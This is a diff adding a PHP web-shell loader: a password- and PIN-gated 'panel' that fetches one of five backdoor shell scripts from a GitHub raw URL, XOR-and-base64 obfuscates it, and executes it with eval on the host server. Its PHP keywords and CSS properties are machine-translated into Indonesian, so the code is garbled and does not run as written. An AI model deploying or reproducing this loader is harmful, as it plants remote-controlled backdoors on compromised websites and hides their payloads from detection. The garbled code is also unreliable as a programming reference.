@@ -1,0 +1,669 @@
+<?php
+ini_set('display_errors', 1);
+ini_set('display_startup_errors', 1);
+pelaporan_kesalahan(E_ALL);
+
+session_start();
+definisikan('AKSES_AMAN', true);
+header('X-Powered-By: none');
+header('Content-Type: text/html; charset=UTF-8');
+
+$hashed_password = '$2a$12$1BL/icF3WaA3AwVn1gNs..UorqoO39PILxpGgvih80Tq39/K.9ldG';
+$hashed_pin = '$2a$12$gRqdH0CK.PbyJMhSd8EykO72478lMU1gHn497t0HlRid4W4dZp7WS';
+
+// ambil konten dari URL
+fungsi geturlsinfo($url) {
+    jika (fungsi_eksekusi_curl ada)) {
+        $conn = curl_init($url);
+        curl_setopt($conn, CURLOPT_RETURNTRANSFER, 1);
+        curl_setopt($conn, CURLOPT_FOLLOWLOCATION, 1);
+        curl_setopt($conn, CURLOPT_SSL_VERIFYPEER, 0);
+        curl_setopt($conn, CURLOPT_SSL_VERIFYHOST, 0);
+        $data = curl_exec($conn);
+        curl_close($conn);
+        kembalikan $data;
+    } elseif (function_exists('file_get_contents')) {
+        mengembalikan file_get_contents($url);
+    }
+    kembalikan false;
+}
+
+// Obfuscation kustom (XOR + base64 + loader)
+fungsi obfuscate_code_custom($code) {
+    $key = 7; // kunci sederhana
+    $out = '';
+    $len = strlen($code);
+    untuk ($i = 0; $i < $len; $i++) {
+        $out .= chr(ord($code[$i]) ^ $key);
+    }
+    $b64 = base64_encode($out);
+
+    $loader = <<<'PHP'
+<?php
+$__k = 7;
+$__s = '%s';
+$__d = base64_decode($__s);
+$__o = '';
+untuk ($__i = 0, $__l = strlen($__d); $__i < $__l; $__i++) {
+    $__o .= chr(ord($__d[$__i]) ^ $__k);
+}
+hapus($__d, $__i, $__l, $__k, $__s);
+evaluasi("?>".$__o);
+PHP;
+
+    kembalikan sprintf($loader, $b64);
+}
+
+fungsi is_logged_in() {
+    kembalikan isset($_SESSION['logged_in']) && $_SESSION['logged_in'] === true;
+}
+
+/* ========================
+   LOGIN BAGIAN SETELAH
+   ======================== */
+
+jika (is_logged_in()) {
+
+    // daftar skrip OBS yang bisa dipilih
+    $skrip = [
+        'obs1' => 'https://raw.githubusercontent.com/135mgmarket-rgb/shell/refs/heads/main/bapet.txt',
+        'obs2' => 'https://raw.githubusercontent.com/135mgmarket-rgb/shell/refs/heads/main/alfa-snoop.txt',
+        'obs3' => 'https://raw.githubusercontent.com/135mgmarket-rgb/shell/refs/heads/main/alfa.php',
+        'obs4' => 'https://raw.githubusercontent.com/135mgmarket-rgb/shell/refs/heads/main/mentahan.txt',
+        'obs5' => 'https://raw.githubusercontent.com/135mgmarket-rgb/shell/refs/heads/main/shellantiwaff-snoop.txt',
+    ];
+
+    // kalau pengguna klik salah satu OBS
+    jika (isset($_GET['run']) && isset($scripts[$_GET['run']])) {
+        $url = $scripts[$_GET['run']];
+        $code = geturlsinfo($url);
+        jika ($code === false) {
+            die("Gagal mengambil script dari $url");
+        }
+
+        // mengaburkan secara otomatis
+        $obf = obfuscate_code_custom($code);
+
+        // jalankan hasil obfuscate
+        eval('?>' . $obf);
+        KELUAR;
+    }
+
+    // jika pilih belum, tampilkan menu panel pilihan OBS
+    ?>
+    <!DOCTYPE html>
+    <html lang="id">
+    <head>
+      <script src="https://cdn.tailwindcss.com"></script>
+        <meta charset="UTF-8">
+        <title>PANEL KONTROL</title>
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+* {box-sizing:border-box;margin:0;padding:0;font-family:system-ui,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif}
+html,body{height:100%}
+body{min-height:100vh;display:flex;align-items:center;justify-content:center;background:linear-gradient(rgba(0,0,0,.55),rgba(0,0,0,.9)),url("https://i.ibb.co/wF1Xr2Pv/generated-image.png");background-position:center;background-repeat:no-repeat;background-size:cover;background-attachment:fixed;color:#e5e7eb}
+.panel-card{width:380px;padding:28px 26px 24px;border-radius:20px;background:rgba(15,23,42,.88);border:1px solid rgba(129,140,248,.35);backdrop-filter:blur(18px);box-shadow:0 24px 60px rgba(0,0,0,.75);position:relative;overflow:hidden}
+.panel-card::before{content:"";position:absolute;inset:-1px;border-radius:inherit;background:radial-gradient(circle at top left,rgba(129,140,248,.55),transparent 60%),radial-gradient(circle at bottom right,rgba(236,72,153,.45),transparent 55%);mix-blend-mode:screen;opacity:.7;pointer-events:none}
+.panel-header{position:relative;margin-bottom:24px}
+.panel-badge{display:inline-flex;align-items:center;gap:6px;padding:3px 9px;border-radius:999px;font-size:10px;text-transform:uppercase;letter-spacing:.16em;border:1px solid rgba(129,140,248,.7);color:#c7d2fe;background:rgba(15,23,42,.9);margin-bottom:8px}
+.panel-badge span{width:6px;height:6px;border-radius:999px;background:#22c55e;box-shadow:0 0 10px rgba(34,197,94,.9)}
+.panel-title{font-size:20px;font-weight:600}
+.panel-sub{font-size:12px;color:#9ca3af;margin-top:2px}
+.carousel-container{position:relative;height:320px;perspective:1000px;margin-top:18px}
+.carousel-track{display:flex;height:100%;transition:transform .5s cubic-bezier(.25,1,.5,1);transform-style:preserve-3d}
+.carousel-card{flex:0 0 280px;height:280px;margin:0 8px;background:rgba(15,23,42,.9);border-radius:20px;border:1px solid;backdrop-filter:blur(20px);box-shadow:0 25px 50px rgba(0,0,0,.6);cursor:pointer;position:relative;overflow:hidden;transition:all .3s ease;text-decoration:none;color:inherit;display:flex;flex-direction:column;padding:20px;align-items:center;justify-content:center}
+.carousel-card:hover{transform:rotateY(5deg) rotateX(3deg) scale(1.02);box-shadow:0 35px 70px rgba(0,0,0,.8)}
+.carousel-card.obs1{
+  warna batas:rgba(34,197,94,.6);
+  latar belakang:gradien linier(135 derajat,rgba(34,197,94,.15),rgba(15,23,42,.95)),url("https://i.ibb.co/tP8h6ZD3/7fb057c45fa894090b7b976cdb82c96c.jpg");
+  Ukuran latar belakang: sampul; Posisi latar belakang: tengah; Pengulangan latar belakang: tanpa pengulangan; Mode pencampuran latar belakang: tumpang tindih
+}
+.carousel-card.obs2{
+  warna batas:rgba(129,140,248,.7);
+  latar belakang:gradien linier(135 derajat,rgba(129,140,248,.15),rgba(15,23,42,.95)),url("https://i.ibb.co/FLchwLD8/c8458d91dc8bec1ef2e229d5a9996369.jpg");
+  Ukuran latar belakang: sampul; Posisi latar belakang: tengah; Pengulangan latar belakang: tanpa pengulangan; Mode pencampuran latar belakang: tumpang tindih
+}
+.carousel-card.obs3{
+  warna batas:rgba(249,115,22,.7);
+  latar belakang:gradien linier(135 derajat,rgba(249,115,22,.18),rgba(6, 11, 22, 0.95)),url("https://i.ibb.co/rKXSRYVk/7c1f177cd5adf4f272c2513300c8bf9d.jpg");
+  Ukuran latar belakang: sampul; Posisi latar belakang: tengah; Pengulangan latar belakang: tanpa pengulangan; Mode pencampuran latar belakang: tumpang tindih
+}
+.carousel-card.obs4{
+  warna batas:rgba(236,72,153,.7);
+  latar belakang:gradien linier(135 derajat,rgba(236,72,153,.18),rgba(15,23,42,.95)),url("https://i.ibb.co/q3vhVQbn/bd38d2561bb3d34c410680a32d3b3c96.jpg");
+  Ukuran latar belakang: sampul; Posisi latar belakang: tengah; Pengulangan latar belakang: tanpa pengulangan; Mode pencampuran latar belakang: tumpang tindih
+}
+.carousel-card.obs5{
+  warna batas:rgba(14,165,233,.8);
+  latar belakang:gradien linier(135 derajat,rgba(14,165,233,.15),rgba(15,23,42,.95)),url("https://i.ibb.co/KzxYk9SW/9a98608f64ae918655940ee17ccd7829.jpg");
+  Ukuran latar belakang: sampul; Posisi latar belakang: tengah; Pengulangan latar belakang: tanpa pengulangan; Mode pencampuran latar belakang: tumpang tindih
+}
+.card-glow{position:absolute;inset:0;border-radius:inherit;background:radial-gradient(circle at top left,rgba(129,140,248,.3),transparent 60%);opacity:0;transition:opacity .3s}
+.carousel-card:hover .card-glow{opacity:1}
+.card-content{height:100%;display:flex;flex-direction:column;justify-content:center;color:#e5e7eb;text-align:center}
+.card-tag{font-size:11px;text-transform:uppercase;letter-spacing:.1em;color:#9ca3af;margin-bottom:4px}
+.card-title{font-size:16px;font-weight:600;margin:8px 0;line-height:1.2}
+.card-desc{font-size:12px;color:#9ca3af}
+.nav-dots{display:flex;justify-content:center;gap:8px;margin-top:16px}
+.dot{width:10px;height:10px;border-radius:50%;background:rgba(129,140,248,.4);cursor:pointer;transition:all .3s}
+.dot.active{background:#818cf8;transform:scale(1.2);box-shadow:0 0 10px rgba(129,140,248,.8)}
+.footer-row{margin-top:18px;display:flex;justify-content:space-between;align-items:center;font-size:11px;color:#6b7280}
+.logout-link{color:#f97373;text-decoration:none}
+.logout-link:hover{text-decoration:underline}
+@media(max-width:480px){.panel-card{width:90%;padding:24px 20px}.carousel-card{flex:0 0 240px;height:240px;margin:0 6px;padding:16px}}
+.nav-btn{position:absolute;top:50%;transform:translateY(-50%);width:45px;height:45px;border-radius:50%;border:2px solid rgba(129,140,248,.6);background:rgba(15,23,42,.8);color:#e5e7eb;font-size:20px;font-weight:bold;cursor:pointer;backdrop-filter:blur(25px);box-shadow:0 10px 30px rgba(0,0,0,.6);transition:all .25s;z-index:20;display:flex;align-items:center;justify-content:center}
+.nav-btn:hover{background:rgba(129,140,248,.2);border-color:rgba(129,140,248,.9);box-shadow:0 15px 40px rgba(129,140,248,.4);transform:translateY(-50%) scale(1.15)}
+.nav-btn.left{left:-25px}
+.nav-btn.right{right:-25px}
+.nav-btn:aktif{transform:translateY(-50%) scale(.95)}
+@media(max-width:480px){.nav-btn{width:40px;height:40px;font-size:18px;left:-15px;right:-15px}}
+
+</style>
+
+    </head>
+    <body>
+        <div class="panel-card">
+            <div class="panel-header">
+                <div class="panel-badge">
+                    <span></span>
+                    SIALAN
+                </div>
+                <div class="panel-title">SELAMAT DATANG DI PANEL NERAKA</div>
+                <div class="panel-sub">PILIH PAHLAWANMU YANG PECUNDANG</div>
+            </div>
+
+            <div class="carousel-container">
+  <!-- TOMBOL PANAH LUAR -->
+  <button class="nav-btn left" onclick="goToSlide((currentSlide-1+5)%5)">‹</button>
+  <button class="nav-btn right" onclick="goToSlide((currentSlide+1)%5)">›</button>
+
+  <!-- 5 KARTU LO -->
+  <div class="carousel-track" id="carouselTrack">
+    <a href="?run=obs1" class="carousel-card obs1">
+      <div class="card-glow"></div>
+      <div class="card-content">
+        <div>
+          <div class="card-tag">PILIH DI SINI YANG LEBIH PECUNDANG</div>
+          <div class="card-title">SHELL BACKDOOR 1</div>
+          <div class="card-desc"></div>
+        </div>
+      </div>
+    </a>
+    <a href="?run=obs2" class="carousel-card obs2">
+      <div class="card-glow"></div>
+      <div class="card-content">
+        <div>
+          <div class="card-tag">PILIH DI SINI YANG LEBIH PECUNDANG</div>
+          <div class="card-title">SHELL BACKDOOR 2</div>
+          <div class="card-desc"></div>
+        </div>
+      </div>
+    </a>
+    <a href="?run=obs3" class="carousel-card obs3">
+      <div class="card-glow"></div>
+      <div class="card-content">
+        <div>
+          <div class="card-tag">PILIH DI SINI YANG LEBIH PECUNDANG</div>
+          <div class="card-title">SHELL BACKDOOR 3</div>
+          <div class="card-desc"></div>
+        </div>
+      </div>
+    </a>
+    <a href="?run=obs4" class="carousel-card obs4">
+      <div class="card-glow"></div>
+      <div class="card-content">
+        <div>
+          <div class="card-tag">PILIH DI SINI YANG LEBIH PECUNDANG</div>
+          <div class="card-title">SHELL BACKDOOR 4</div>
+          <div class="card-desc"></div>
+        </div>
+      </div>
+    </a>
+    <a href="?run=obs5" class="carousel-card obs5">
+      <div class="card-glow"></div>
+      <div class="card-content">
+        <div>
+          <div class="card-tag">PILIH DI SINI YANG LEBIH PECUNDANG</div>
+          <div class="card-title">SHELL BACKDOOR 5</div>
+          <div class="card-desc"></div>
+        </div>
+      </div>
+    </a>
+  </div>
+</div>
+        <script>const track=document.getElementById('carouselTrack'),dots=document.querySelectorAll('.dot');let currentSlide=0;const totalSlides=5;const cardWidth=296;function goToSlide(slide){currentSlide=slide;track.style.transform=`translateX(${-slide*cardWidth}px)`;dots.forEach((dot,i)=>dot.classList.toggle('active',i===slide))}dots.forEach((dot,index)=>dot.addEventListener('click',()=>goToSlide(index)));setInterval(()=>{currentSlide=(currentSlide+1)%totalSlides;goToSlide(currentSlide)},4000);document.querySelectorAll('.carousel-card').forEach(card=>{card.addEventListener('mousemove',e=>{const rect=card.getBoundingClientRect(),x=e.clientX-rect.left,y=e.clientY-rect.top,cx=rect.width/2,cy=rect.height/2,rx=(y-cy)/20,ry=(cx-x)/20;card.style.transform=`rotateX(${rx}deg) rotateY(${ry}deg) scale(1.02)`});card.addEventListener('mouseleave',()=>card.style.transform='rotateX(0deg) rotateY(0deg) scale(1)')});
+</script>
+
+
+    </body>
+    </html>
+    <?php
+    KELUAR;
+}
+
+/* ========================
+   LOGIN PROSES
+   ======================== */
+
+jika (isset($_GET['logout'])) {
+    $_SESSION = [];
+    session_destroy();
+    header("Lokasi: " . $_SERVER['PHP_SELF']);
+    KELUAR;
+}
+
+$error = '';
+
+jika (isset($_POST['password']) && isset($_POST['pin'])) {
+    $kata_sandi_dimasukkan = $_POST['kata_sandi'];
+    $entered_pin = $_POST['pin'];
+
+    Jika (password_verify($entered_password, $hashed_password) && password_verify($entered_pin, $hashed_pin)) {
+        // session hardening: regenerate id setelah sukses login
+        session_regenerate_id(true);
+        $_SESSION['logged_in'] = true;
+        header("Lokasi: " . $_SERVER['PHP_SELF']);
+        KELUAR;
+    } kalau tidak {
+        $error = "Hei! Pecundang ini benar-benar bodoh!";
+    }
+}
+?>
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>MASUK</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    .carousel-container {
+  posisi: relatif;
+  tinggi: 320px;
+  perspektif: 1000px;
+  margin-atas: 18px;
+}
+.carousel-track {
+  tampilan: fleksibel;
+  tinggi: 100%;
+  transisi: transformasi 0.5s kubik-bezier(0.25, 1, 0.5, 1);
+  transform-style: preserve-3d;
+}
+.kartu-carousel {
+  flex: 0 0 280px;
+  tinggi: 280px;
+  margin: 0 8px;
+  latar belakang: rgba(15, 23, 42, 0.9);
+  radius batas: 20px;
+  batas: 1px solid;
+  filter latar belakang: buram(20px);
+  bayangan kotak: 0 25px 50px rgba(0,0,0,0.6);
+  kursor: penunjuk;
+  posisi: relatif;
+  overflow: tersembunyi;
+  transisi: semua kemudahan 0,3 detik;
+  transform: rotateY(0deg) rotateX(0deg) scale(1);
+}
+.carousel-card:hover {
+  transform: rotateY(5deg) rotateX(3deg) scale(1.02);
+  bayangan kotak: 0 35px 70px rgba(0,0,0,0.8);
+}
+.carousel-card.obs1 { border-color: rgba(34,197,94,0.6); }
+.carousel-card.obs2 { border-color: rgba(129,140,248,0.7); }
+.carousel-card.obs3 { border-color: rgba(249,115,22,0.7); }
+.carousel-card.obs4 { border-color: rgba(236,72,153,0.7); }
+.carousel-card.obs5 { border-color: rgba(14,165,233,0.8); }
+.card-glow {
+  posisi: absolut;
+  sisipan: 0;
+  radius batas: mewarisi;
+  latar belakang: gradien radial (lingkaran di kiri atas, rgba (129,140,248,0.3), transparan 60%);
+  opasitas: 0;
+  transisi: opasitas 0,3 detik kemudahan;
+}
+.carousel-card:hover .card-glow { opacity: 1; }
+.konten-kartu {
+  padding: 20px;
+  tinggi: 100%;
+  tampilan: fleksibel;
+  arah-fleksibel: kolom;
+  justify-content: space-between;
+  warna: #e5e7eb;
+}
+.tag-kartu {
+  ukuran font: 11px;
+  transformasi teks: huruf besar;
+  spasi antar huruf: 0,1em;
+  warna: #9ca3af;
+}
+.judul-kartu {
+  ukuran font: 16px;
+  ketebalan font: 600;
+  margin: 8px 0;
+}
+.deskripsi kartu {
+  ukuran font: 12px;
+  warna: #9ca3af;
+}
+.nav-dots {
+  tampilan: fleksibel;
+  justify-content: center;
+  jarak: 8px;
+  margin-atas: 16px;
+}
+.titik {
+  lebar: 10px;
+  tinggi: 10px;
+  radius-batas: 50%;
+  latar belakang: rgba(129,140,248,0.4);
+  kursor: penunjuk;
+  transisi: semua kemudahan 0,3 detik;
+}
+.dot.aktif {
+  latar belakang: #818cf8;
+  transformasi: skala(1.2);
+  bayangan kotak: 0 0 10px rgba(129,140,248,0.8);
+}
+/* Sisanya panel CSS lama kamu tetap */
+    * {
+      ukuran kotak: kotak-batas;
+      margin: 0;
+      padding: 0;
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+    }
+    html, body {
+      tinggi: 100%;
+    }
+    tubuh {
+      min-height: 100vh;
+      tampilan: fleksibel;
+      sejajarkan item: tengah;
+      justify-content: center;
+      latar belakang:
+        gradien linier(rgba(0,0,0,0.55), rgba(0,0,0,0.9)),
+        url("https://i.ibb.co/wF1Xr2Pv/generated-image.png");
+      posisi latar belakang: tengah tengah;
+      latar belakang berulang: tidak berulang;
+      ukuran latar belakang: sampul;
+      lampiran latar belakang: tetap;
+      overflow: tersembunyi;
+    }
+    .kartu-login,
+    .input-wrapper input,
+    .tombol-utama {
+      transisi:
+        transformasi 0,18 detik kemudahan,
+        bayangan kotak dengan kemudahan 0,18 detik,
+        border-color 0.18s ease,
+        latar belakang 0,18 detik kemudahan,
+        filter 0.18s ease;
+    }
+    .login-card {
+      lebar: 360px;
+      padding: 32px 30px 28px;
+      radius batas: 20px;
+      latar belakang: rgba(15, 23, 42, 0.78);
+      batas: 1px solid rgba(129, 140, 248, 0.35);
+      filter latar belakang: buram(18px);
+      -webkit-backdrop-filter: blur(18px);
+      bayangan kotak: 0 24px 60px rgba(0, 0, 0, 0.75);
+      warna: #e5e7eb;
+      opasitas: 0;
+      transformasi: translasiY(12px);
+      animasi: kartu masuk 0,7 detik, pergerakan keluar perlahan ke depan,
+                 card-float 5s ease-in-out infinite 0.7s;
+      posisi: relatif;
+      overflow: tersembunyi;
+    }
+    .login-card::before {
+      isi: "";
+      posisi: absolut;
+      sisipan: -1px;
+      radius batas: mewarisi;
+      latar belakang:
+        gradien radial (lingkaran di kiri atas, rgba (129, 140, 248, 0.55), transparan 60%),
+        radial-gradient(lingkaran di kanan bawah, rgba(236, 72, 153, 0.45), transparan 55%);
+      mode-campur-campur: layar;
+      opasitas: 0,8;
+      pointer-events: none;
+    }
+    .login-card:hover {
+      bayangan kotak:
+        0 0 0 1px rgba(129, 140, 248, 0.4),
+        0 26px 70px rgba(15, 23, 42, 0.95);
+      transformasi: translasiY(8px);
+    }
+    .lencana {
+      tampilan: inline-flex;
+      sejajarkan item: tengah;
+      jarak: 6px;
+      padding: 3px 9px;
+      radius batas: 999px;
+      ukuran font: 10px;
+      transformasi teks: huruf besar;
+      spasi antar huruf: 0,16em;
+      batas: 1px solid rgba(129, 140, 248, 0.7);
+      warna: #c7d2fe;
+      latar belakang: rgba(15, 23, 42, 0.9);
+      margin-bottom: 10px;
+      opasitas: 0;
+      transformasi: translasiY(6px);
+      animasi: geser ke atas 0,5 detik, perlahan keluar 0,5 detik ke depan;
+    }
+    .badge-dot {
+      lebar: 6px;
+      tinggi: 6px;
+      radius batas: 999px;
+      latar belakang: #22c55e;
+      bayangan kotak: 0 0 10px rgba(34, 197, 94, 0.9);
+    }
+    .judul {
+      ukuran font: 24px;
+      margin-bottom: 4px;
+      posisi: relatif;
+      overflow: tersembunyi;
+      spasi putih: tidak ada pembungkus;
+      animasi: ketik 1.3s langkah(20, akhir) 0.3s maju;
+      opasitas: 0;
+    }
+    .subjudul {
+      ukuran font: 13px;
+      warna: #9ca3af;
+      margin-bottom: 16px;
+    }
+    .kesalahan {
+      margin-atas: 4px;
+      margin-bawah: 12px;
+      padding: 8px 10px;
+      radius batas: 8px;
+      ukuran font: 11px;
+      warna: #fecaca;
+      latar belakang: rgba(185, 28, 28, 0.18);
+      batas: 1px solid rgba(248, 113, 113, 0.55);
+      filter latar belakang: buram(10px);
+      -webkit-backdrop-filter: blur(10px);
+    }
+    .grup input {
+      margin-bottom: 16px;
+      opasitas: 0;
+      transformasi: translasiY(10px);
+      animasi: geser ke atas 0,6 detik, perlahan keluar ke depan;
+    }
+    .input-group:nth-of-type(1) { animation-delay: 0.7s; }
+    .input-group:nth-of-type(2) { animation-delay: 0.85s; }
+    label grup input {
+      tampilkan: blok;
+      ukuran font: 13px;
+      margin-bawah: 6px;
+      warna: #d1d5db;
+    }
+    .pembungkus input {
+      posisi: relatif;
+    }
+    .input-wrapper span.icon {
+      posisi: absolut;
+      inset-block: 0;
+      kiri: 10px;
+      tampilan: fleksibel;
+      sejajarkan item: tengah;
+      ukuran font: 14px;
+      warna: #6b7280;
+      pointer-events: none;
+    }
+    .input-wrapper input {
+      lebar: 100%;
+      padding: 10px 12px 10px 30px;
+      radius batas: 10px;
+      batas: 1px solid rgba(51, 65, 85, 0.9);
+      latar belakang: gradien linier (135 derajat,
+                   rgba(15, 23, 42, 0.95),
+                   rgba(30, 41, 59, 0.95));
+      warna: #f9fafb;
+      ukuran font: 14px;
+      Garis besar: tidak ada;
+    }
+    .pembungkus input input::placeholder {
+      warna: #6b7280;
+    }
+    .pembungkus input:fokus {
+      warna batas: #818cf8;
+      bayangan kotak:
+        0 0 0 1px rgba(129, 140, 248, 0.9),
+        0 0 20px rgba(129, 140, 248, 0.55);
+      latar belakang: rgba(15, 23, 42, 1);
+      transformasi: translasiY(-1px);
+    }
+    .tombol-utama {
+      lebar: 100%;
+      margin-atas: 4px;
+      padding: 10px 16px;
+      radius batas: 999px;
+      batas: tidak ada;
+      latar belakang: gradien linier (135 derajat, #6366f1, #a855f7, #ec4899);
+      warna: #f9fafb;
+      ketebalan font: 600;
+      ukuran font: 14px;
+      kursor: penunjuk;
+      spasi antar huruf: 0,04em;
+      bayangan kotak: 0 16px 38px rgba(88, 28, 135, 0.8);
+      opasitas: 0;
+      transformasi: translasiY(10px);
+      animasi: geser ke atas 0,6 detik, turun perlahan 1,05 detik ke depan;
+    }
+    .btn-primary:hover {
+      transformasi: translasiY(-2px);
+      bayangan kotak: 0 22px 50px rgba(91, 33, 182, 0.95);
+      filter: kecerahan(1.08);
+    }
+    .btn-primary:aktif {
+      transformasi: translasiY(0);
+      bayangan kotak: 0 10px 25px rgba(79, 70, 229, 0.8);
+    }
+    .petunjuk {
+      margin-atas: 10px;
+      ukuran font: 11px;
+      warna: #9ca3af;
+      perataan teks: tengah;
+      opasitas: 0;
+      transformasi: translasiY(6px);
+      animasi: geser ke atas 0,6 detik, turun perlahan 1,2 detik ke depan;
+    }
+    .bola {
+      posisi: absolut;
+      radius batas: 999px;
+      filter: blur(30px);
+      opasitas: 0,7;
+      indeks z: -1;
+    }
+    .orb.orb-1 {
+      lebar: 180px;
+      tinggi: 180px;
+      latar belakang: #4f46e5;
+      atas: -60px;
+      kanan: -40px;
+      animasi: orb-move-1 12s ease-in-out tak terbatas;
+    }
+    .orb.orb-2 {
+      lebar: 140px;
+      tinggi: 140px;
+      latar belakang: #ec4899;
+      bawah: -40px;
+      kiri: -30px;
+      animasi: orb-move-2 16s ease-in-out tak terbatas;
+    }
+    @keyframes card-in {
+      ke { opasitas: 1; transformasi: translasiY(0); }
+    }
+    @keyframes card-float {
+      0%, 100% { transform: translateY(0); }
+      50% { transform: translateY(-6px); }
+    }
+    @keyframes ketik {
+      0% { lebar: 0; opasitas: 1; }
+      100% { lebar: 100%; opasitas: 1; }
+    }
+    @keyframes slide-up {
+      ke { opasitas: 1; transformasi: translasiY(0); }
+    }
+    @keyframes orb-move-1 {
+      0%, 100% { transform: translate(0, 0); }
+      50% { transform: translate(-20px, 10px); }
+    }
+    @keyframes orb-move-2 {
+      0%, 100% { transform: translate(0, 0); }
+      50% { transform: translate(25px, -15px); }
+    }
+    @media (max-width: 480px) {
+      .login-card {
+        lebar: 90%;
+        padding: 24px 20px 22px;
+      }
+      .judul {
+        ukuran font: 20px;
+      }
+    }
+    
+  </style>
+</head>
+<body>
+
+  <div class="login-card">
+    <div class="orb orb-1"></div>
+    <div class="orb orb-2"></div>
+
+    <div class="badge">
+      <span class="badge-dot"></span>
+      KHUSUS AREA ADMIN
+    </div>
+
+    <h2 class="title">SELAMAT DATANG DI NERAKA</h2>
+    <p class="subtitle">DASAR PECUNDANG, ITU AKAN DATANG</p>
+
+    <?php if (!empty($error)): ?>
+      <div class="error"><?php echo htmlspecialchars($error, ENT_QUOTES, 'UTF-8'); ?></div>
+    <?php endif; ?>
+
+    <form method="post" autocomplete="off">
+      <div class="input-group">
+        <label for="password">Kata Sandi</label>
+        <div class="input-wrapper">
+          <span class="icon">🔑</span>
+          <input type="password" id="password" name="password" placeholder="MASUKKAN KATA SANDIMU DI SINI" required>
+        </div>
+      </div>
+
+      <div class="input-group">
+        <label for="pin">PIN</label>
+        <div class="input-wrapper">
+          <span class="icon">🔒</span>
+          <input type="password" id="pin" name="pin" placeholder="MASUKKAN PIN ANDA" maxlength="6" required>
+        </div>
+      </div>
+
+      <button type="submit" class="btn-primary">KLIK DI SINI, KALAH!</button>
+
+      <p class="hint">DASAR BAJINGAN SIALAN!</p>
+    </form>
+  </div>
+
+</body>
+</html>
